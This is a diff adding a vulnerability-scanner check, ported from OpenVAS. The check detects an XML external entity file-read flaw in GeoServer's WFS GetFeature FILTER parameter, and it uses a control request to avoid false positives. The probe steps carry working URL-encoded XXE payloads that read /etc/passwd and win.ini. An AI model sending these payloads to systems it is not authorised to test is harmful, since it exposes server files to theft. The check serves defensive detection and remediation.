@@ -1,0 +1,149 @@
+# GeoServer WFS GetFeature filter XML external entity file read (no CVE)
+#
+# GeoServer 2.5.x before 2.5.5.1, 2.6.x before 2.6.4 and 2.7.x before 2.7.1.1 resolve external entities in the FILTER
+# parameter of a WFS GetFeature request, so a DOCTYPE with a file:// entity placed in a property name returns the
+# file's content in the error message.
+#
+# Detection (QoD 75, non-intrusive: read-only GET requests), under /geoserver and the web root:
+#   1. wfs?request=GetCapabilities must list a feature type; its name is read from the FeatureTypeList.
+#   2. GetFeature with an entity for file:///etc/passwd (or windows/win.ini) must answer with the file content.
+#   3. Control: the same request for a file that cannot exist must not return a system file, so a server that echoes
+#      or fabricates content is not reported.
+# The file content is never copied into the finding.
+#
+# Ported from OpenVAS/Greenbone NASL 2015/gb_geoserver_xxe_08_15.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.105320); improvement: nonexistent-file control.
+uid: 1ba8e336-0c2e-4867-b8ed-14ca33d3769d
+name: "GeoServer WFS filter XML external entity file read"
+description: |
+  GeoServer releases before 2.5.5.1, 2.6.4 and 2.7.1.1 process external entities of the FILTER parameter of WFS
+  GetFeature requests, which lets a request read local files through the error message.
+
+  The test reads a feature type name from the WFS capabilities, then sends a GetFeature request whose FILTER declares
+  an entity for file:///etc/passwd (and windows/win.ini) and reports the finding when the reply holds that file. A
+  request for a file that cannot exist must not return a system file. Only reads are sent and the content is not
+  stored in the finding.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [geoserver, xxe, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://geoserver.org/"
+  # OpenVAS/Greenbone NASL 2015/gb_geoserver_xxe_08_15.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-caps
+    action: set_var
+    var_name: caps
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/geoserver", ""]
+
+  - id: init-ft
+    action: set_var
+    var_name: ft
+    var_value: {name: ""}
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {status: 0, body: ""}
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: fetch-caps
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/wfs?request=GetCapabilities"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: caps
+
+  - id: feature
+    action: script
+    code: |
+      let b = if type_of(caps.body) == "string" { caps.body } else { "" };
+      let m = eregmatch("(?s)<FeatureTypeList>.*?Name>([^<]+)<", b);
+      #{ name: if m.len() > 1 { m[1] } else { "" } }
+    store_as: ft
+
+  - id: probe-passwd
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/wfs?request=GetFeature&SERVICE=WFS&VERSION=1.0.0&TYPENAME={{ft.name}}&FILTER=%3C%3Fxml%20version%3D%221.0%22%20encoding%3D%22ISO-8859-1%22%3F%3E%20%3C!DOCTYPE%20foo%20[%20%3C!ENTITY%20xxe%20SYSTEM%20%22file%3A%2F%2F/etc/passwd%22%20%3E]%3E%3CFilter%20%3E%3CPropertyIsEqualTo%3E%3CPropertyName%3E%26xxe%3B%3C%2FPropertyName%3E%3CLiteral%3EBrussels%3C%2FLiteral%3E%3C%2FPropertyIsEqualTo%3E%3C%2FFilter%3E"
+    condition: 'caps.status == 200 && ft.name != ""'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: pw
+
+  - id: probe-winini
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/wfs?request=GetFeature&SERVICE=WFS&VERSION=1.0.0&TYPENAME={{ft.name}}&FILTER=%3C%3Fxml%20version%3D%221.0%22%20encoding%3D%22ISO-8859-1%22%3F%3E%20%3C!DOCTYPE%20foo%20[%20%3C!ENTITY%20xxe%20SYSTEM%20%22file%3A%2F%2F/windows/win.ini%22%20%3E]%3E%3CFilter%20%3E%3CPropertyIsEqualTo%3E%3CPropertyName%3E%26xxe%3B%3C%2FPropertyName%3E%3CLiteral%3EBrussels%3C%2FLiteral%3E%3C%2FPropertyIsEqualTo%3E%3C%2FFilter%3E"
+    condition: 'caps.status == 200 && ft.name != ""'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: wi
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/wfs?request=GetFeature&SERVICE=WFS&VERSION=1.0.0&TYPENAME={{ft.name}}&FILTER=%3C%3Fxml%20version%3D%221.0%22%20encoding%3D%22ISO-8859-1%22%3F%3E%20%3C!DOCTYPE%20foo%20[%20%3C!ENTITY%20xxe%20SYSTEM%20%22file%3A%2F%2F/etc/{{g.ctl}}%22%20%3E]%3E%3CFilter%20%3E%3CPropertyIsEqualTo%3E%3CPropertyName%3E%26xxe%3B%3C%2FPropertyName%3E%3CLiteral%3EBrussels%3C%2FLiteral%3E%3C%2FPropertyIsEqualTo%3E%3C%2FFilter%3E"
+    condition: 'caps.status == 200 && ft.name != "" && (pw.status > 0 || wi.status > 0)'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let p = if type_of(pw.body) == "string" { pw.body } else { "" };
+      let w = if type_of(wi.body) == "string" { wi.body } else { "" };
+      let c = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      let pat = "root:.*:0:[01]:|(?i)\\[(fonts|extensions|mci extensions)\\]";
+      let hit = ereg(pat, p) || ereg(pat, w);
+      let bad = ereg(pat, c);
+      #{ ok: hit && ctl.status > 0 && !bad }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "GeoServer WFS filter XML external entity file read"
+        description: "A WFS GetFeature request whose FILTER declared a file:// entity returned the content of a system file, while the same request for a file that does not exist did not."
+        remediation: "Upgrade GeoServer to 2.5.5.1, 2.6.4, 2.7.1.1 or later."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/wfs GetFeature with a file:// entity in FILTER returned a system file (content not recorded)"
+      stop: true
